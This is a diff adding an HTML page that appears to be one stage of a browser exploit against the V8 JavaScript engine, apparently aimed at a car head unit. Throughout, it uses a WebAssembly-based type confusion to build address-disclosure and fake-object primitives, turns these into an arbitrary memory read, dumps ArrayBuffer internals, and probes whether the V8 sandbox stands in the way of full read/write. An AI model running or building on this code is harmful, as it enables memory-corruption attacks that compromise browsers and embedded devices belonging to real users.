@@ -1,0 +1,262 @@
+<!doctype html>
+<meta charset="utf-8" />
+<title>T09 — Reach Probe</title>
+<style>
+ body{margin:0;background:#0b0b0b;color:#0f0;font:14px monospace;padding:12px;white-space:pre-wrap}
+ .prev{color:#8b949e}
+</style>
+<pre id="out">RUNNING</pre>
+<script>
+"use strict";
+// T09 - if a memory read exists at all, how far does it reach?
+//
+// T07.x established the store path is unusable on the target. This page asks a
+// different question and answers it with a calibrated, read-only primitive.
+//
+// The read shape was found empirically (see the bench log, round 34):
+//   * a fake JSArray whose `elements` points at an arbitrary address works
+//   * a fake JSArray whose `elements` points at a fake elements object built
+//     inside the same object CRASHES the renderer - so only the first is used
+//   * the word read is at  elements + 6
+//   * `elements` is planted as a Smi-encoded word, so it is always odd, which
+//     means only ODD addresses are reachable
+//   * the returned value is the word shifted right by one, so bit 0 of every
+//     word is not recoverable
+//
+//   stage 0  disclose addresses
+//   stage 1  calibrate `elements + 6` against a string whose bytes we chose
+//   stage 2  dump a JSArrayBuffer's internal words
+//   stage 3  decide raw pointer vs table handle, i.e. sandbox on or off
+//
+// Progress checkpoints to localStorage before each risky step; "?show" prints
+// the stored trail and stops, so a crashed run can be inspected safely.
+
+const out = document.getElementById("out");
+const log = (s, cls) => {
+  const el = document.createElement("span");
+  if (cls) el.className = cls;
+  el.textContent = "\n" + s;
+  out.appendChild(el);
+};
+
+const KEY = "t09-reach-probe";
+const W = 90000;
+const KEEP = [];
+let salt = 0;
+
+const SMI_ARRAY_MAP = 0x0007185Dn;
+const EMPTY_FIXED_ARRAY = 0x000007BDn;
+const INLINE = 0x0cn;
+const ADDR_DELTA = 6n;      // measured: word address = elements + 6
+
+let cur;
+function resume() {
+  let prev = null;
+  try { prev = JSON.parse(localStorage.getItem(KEY) || "null"); } catch (e) { prev = null; }
+  if (prev && prev.lines && prev.lines.length) {
+    log("PREVIOUS RUN (" + (prev.stamp || "?") + ")", "prev");
+    for (const l of prev.lines) log("  " + l, "prev");
+    log("");
+  }
+  cur = { stamp: new Date().toISOString().replace("T", " ").slice(0, 19), lines: [] };
+  save();
+}
+function save() { try { localStorage.setItem(KEY, JSON.stringify(cur)); } catch (e) {} }
+function note(s) { cur.lines.push(s); save(); }
+const SHOW_ONLY = location.search.indexOf("show") >= 0;
+// the bulk dump costs a fresh holder + materialise per word, which is slow on
+// a car head unit, so it is opt-in: add ?deep to the URL.
+const DEEP = location.search.indexOf("deep") >= 0;
+
+const wb = new Uint8Array([0,97,115,109,1,0,0,0,1,12,3,96,0,0,96,0,1,111,96,0,1,126,2,16,1,3,101,110,118,8,99,97,108,108,98,97,99,107,0,0,3,3,2,1,2,6,11,2,111,1,208,111,11,126,1,66,0,11,7,27,4,5,103,95,114,101,102,3,0,5,103,95,105,54,52,3,1,2,114,114,0,1,2,114,108,0,2,10,15,2,6,0,16,0,35,0,11,6,0,16,0,35,1,11]);
+const wm = new WebAssembly.Module(wb);
+
+function newHand() {
+  const h = { armed: false, ap: null, ex: null };
+  const inst = new WebAssembly.Instance(wm, {
+    env: { callback: () => { if (h.armed) h.ap.deopt = 1; } }
+  });
+  h.ex = inst.exports;
+  KEEP.push(inst);
+  return h;
+}
+function addrHand(t) {
+  const h = newHand(), ex = h.ex;
+  function A() {} function B() {}
+  Object.defineProperty(A.prototype, "x", { get: ex.rl, configurable: true });
+  Object.defineProperty(B.prototype, "x", { get: ex.rr, configurable: true });
+  const f = eval("(function af_" + (salt++) + "(o){return o.x;})");
+  const i = new A(), r = new B();
+  KEEP.push(A, B, f, i, r);
+  ex.g_ref.value = t; ex.g_i64.value = 43n;
+  h.armed = false; h.ap = B.prototype;
+  for (let k = 0; k < W; k++) { f(i); f(i); f(r); }
+  f(i); h.armed = true;
+  const x = f(r);
+  return (typeof x === "bigint") ? x : null;
+}
+function viewOnce(addr) {
+  const h = newHand(), ex = h.ex;
+  function A() {} function B() {}
+  Object.defineProperty(A.prototype, "x", { get: ex.rr, configurable: true });
+  Object.defineProperty(B.prototype, "x", { get: ex.rl, configurable: true });
+  const f = eval("(function mf_" + (salt++) + "(o){return o.x;})");
+  const r = new A(), i = new B();
+  KEEP.push(A, B, f, r, i);
+  ex.g_ref.value = { ph: 1 }; ex.g_i64.value = addr;
+  h.armed = false; h.ap = B.prototype;
+  for (let k = 0; k < W; k++) { f(r); f(r); f(i); }
+  f(r); h.armed = true;
+  const x = f(i);
+  if ((typeof x === "object" && x !== null) || typeof x === "function") return x;
+  return null;
+}
+const putPtr = (h, f, P) => { h[f] = Number((P - 1n) >> 1n); };
+const hex8 = (w) => "0x" + w.toString(16).padStart(8, "0");
+
+// A cell is a throw-away holder object plus its address. Reusing ONE holder
+// for several reads degrades the materialise the same way the vehicle does, so
+// every read gets a brand-new cell - that is the shape that reproduces
+// reliably (it is how the offset table below was measured).
+function makeCell() {
+  const o = {};
+  const h = { f0:o,f1:o,f2:o,f3:o,f4:o,f5:o,f6:o,f7:o,f8:o,f9:o };
+  KEEP.push(o, h);
+  let a = null;
+  for (let n = 0; n < 4 && !a; n++) a = addrHand(h);
+  if (!a) return null;
+  return { h: h, addr: a & ~1n };
+}
+
+// read the 32-bit word the planted elements value lands on: { word, at } | null
+function readAt(elementsValue) {
+  const cell = makeCell();
+  if (!cell) return null;
+  putPtr(cell.h, "f0", SMI_ARRAY_MAP);
+  putPtr(cell.h, "f1", EMPTY_FIXED_ARRAY);
+  putPtr(cell.h, "f2", (elementsValue & 0xffffffffn) | 1n);
+  cell.h.f3 = 0x3fffffff;
+  let fa = null;
+  for (let n = 0; n < 2 && !fa; n++) fa = viewOnce((cell.addr + INLINE) | 1n);
+  if (!fa) return null;
+  const v = fa[0];
+  if (typeof v !== "number") return null;
+  return { word: (2n * BigInt(v)) & 0xffffffffn, at: ((elementsValue & 0xffffffffn) | 1n) + ADDR_DELTA };
+}
+
+try {
+  resume();
+  if (SHOW_ONLY) { log("(show mode: stored trail above, not running)"); throw 0; }
+  log("T09 - reach probe");
+  log("");
+
+  const STR = "ABCDEFGH";
+  KEEP.push(STR);
+
+  log("stage 0: address disclosure");
+  const cell0 = makeCell();
+  let Sa = null;
+  for (let n = 0; n < 4 && !Sa; n++) Sa = addrHand(STR);
+  if (!cell0 || !Sa) {
+    log("  addrof unavailable");
+    note("stage0: addrof failed");
+    log("");
+    log("RESULT: no address disclosure; nothing further is possible");
+    throw 0;
+  }
+  const holderAddr = cell0.addr;
+  const St = Sa & ~1n;
+  note("stage0: holder=0x" + holderAddr.toString(16) + " string=0x" + St.toString(16));
+  log("  holder = 0x" + holderAddr.toString(16));
+  log("  string = 0x" + St.toString(16));
+  log("  cage   = 0x" + (holderAddr & 0xffffffff00000000n).toString(16));
+  log("");
+
+  log("stage 1: calibrate the read primitive against \"ABCDEFGH\"");
+  log("  (elements -> word is a linear map; find the one that lands on the text)");
+  let delta = null;
+  for (let k = 2n; k <= 12n && delta === null; k += 2n) {
+    let r = null;
+    try { r = readAt(St + k); } catch (e) { r = null; }
+    if (!r) { log("  string+" + k + ": view unavailable"); break; }
+    const w = r.word;
+    const hit = ((w & 0xffffff00n) === 0x43424100n) || (w === 0x44434241n) || (w === 0x44434240n);
+    log("  string+" + String(k).padStart(2, " ") + " -> " + hex8(w) +
+        (hit ? "   <-- MATCH, the text is in this word" : ""));
+    if (hit) { delta = (St + BigInt(k)) - (w === 0x43424100n ? (St + 0xbn) : (St + 0xcn)); note("stage1: matched at string+" + k); }
+  }
+  if (delta === null) {
+    log("  no offset reproduced the known text");
+    note("stage1: calibration failed");
+    log("");
+    log("RESULT: no usable memory read on this target");
+    throw 0;
+  }
+  log("");
+
+  if (!DEEP) {
+    log("stage 2: skipped (add ?deep to the URL to dump an ArrayBuffer)");
+    note("stage2: skipped");
+    log("");
+    log("RESULT: memory read available - odd addresses only, bit 0 of each word lost");
+    throw 0;
+  }
+
+  log("stage 2: read a JSArrayBuffer's internal words");
+  const buf = new ArrayBuffer(0x1337);
+  const u8 = new Uint8Array(buf);
+  for (let i = 0; i < 16; i++) u8[i] = 0xA0 + i;
+  KEEP.push(buf, u8);
+  let Ba = null;
+  for (let n = 0; n < 4 && !Ba; n++) Ba = addrHand(buf);
+  if (!Ba) { log("  addrof(ArrayBuffer) failed"); throw 0; }
+  const Bt = Ba & ~1n;
+  note("stage2: buffer=0x" + Bt.toString(16));
+  log("  ArrayBuffer = 0x" + Bt.toString(16) + "   byteLength = 0x1337");
+  log("  (only odd addresses are reachable and bit 0 of each word is lost,");
+  log("   so the actual address read is printed next to each value)");
+  log("");
+
+  const dump = [];
+  for (let off = 0n; off < 0x28n; off += 4n) {
+    let r = null;
+    try { r = readAt(Bt + off); } catch (e) { r = null; }
+    dump.push(r);
+    if (!r) { log("  +" + off.toString(16).padStart(2, "0") + "  (unreachable)"); continue; }
+    const w = r.word;
+    const tag =
+      (w === 0x1337n || w === 0x266En) ? "   <- byteLength 0x1337"
+      : (w >= 0x7f000000n && w <= 0x7fffffffn) ? "   <- looks like the HIGH half of a 64-bit pointer"
+      : (w !== 0n && w <= 0xffffn) ? "   <- small value, possible table handle"
+      : "";
+    log("  +" + off.toString(16).padStart(2, "0") + "  " + hex8(w) +
+        "  @0x" + r.at.toString(16) + tag);
+  }
+  note("stage2: dump " + dump.map((r) => r ? hex8(r.word) : "?").join(" "));
+
+  log("");
+  log("stage 3: reading");
+  let ptrLike = 0, smallLike = 0;
+  for (const r of dump) {
+    if (!r) continue;
+    const w = r.word;
+    if (w >= 0x7f000000n && w <= 0x7fffffffn) ptrLike++;
+    if (w !== 0n && w <= 0xffffn) smallLike++;
+  }
+  if (ptrLike > 0) {
+    log("  " + ptrLike + " field(s) look like the high half of a real user-space pointer");
+    log("  => the buffer's data pointer may be stored raw rather than as a table handle");
+    log("     that would mean a heap write could be upgraded to process-wide R/W");
+  } else {
+    log("  no field looks like a raw user-space pointer" +
+        (smallLike ? " (" + smallLike + " small values seen)" : ""));
+    log("  => pointer-sized fields are small values, i.e. table handles");
+    log("     consistent with the V8 sandbox: the heap primitive stays in the 4 GB cage");
+  }
+  note("stage3: ptrLike=" + ptrLike + " smallLike=" + smallLike);
+  log("");
+  log("RESULT: memory read available (odd addresses only, bit 0 lost)");
+} catch (e) {
+  if (e !== 0) log("EXC: " + ((e && e.message) || e));
+}
+</script>
